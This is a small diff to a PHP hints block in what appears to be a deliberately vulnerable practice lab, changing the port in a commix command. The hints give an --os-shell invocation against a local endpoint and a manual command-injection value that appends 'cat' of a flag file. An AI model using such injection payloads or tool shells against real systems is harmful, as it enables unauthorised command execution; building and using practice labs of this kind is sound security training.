@@ -63,7 +63,7 @@ doc_open('ServerTools', $css);
 
     <?=hints_block([
       'The host goes straight into a shell command with the output reflected — the easiest kind of injection point. This one is for practising the tool.',
-      'Point commix at the POST parameter: <code>commix --url=&quot;http://127.0.0.1:8080/u_commix/&quot; --data=&quot;host=127.0.0.1&quot; --os-shell</code>.',
+      'Point commix at the POST parameter: <code>commix --url=&quot;http://127.0.0.1:8082/u_commix/&quot; --data=&quot;host=127.0.0.1&quot; --os-shell</code>.',
       'From the commix shell, <code>cat /flags/commix.flag</code>. (By hand: <code>host=127.0.0.1;cat /flags/commix.flag</code>.)',
     ])?>
 
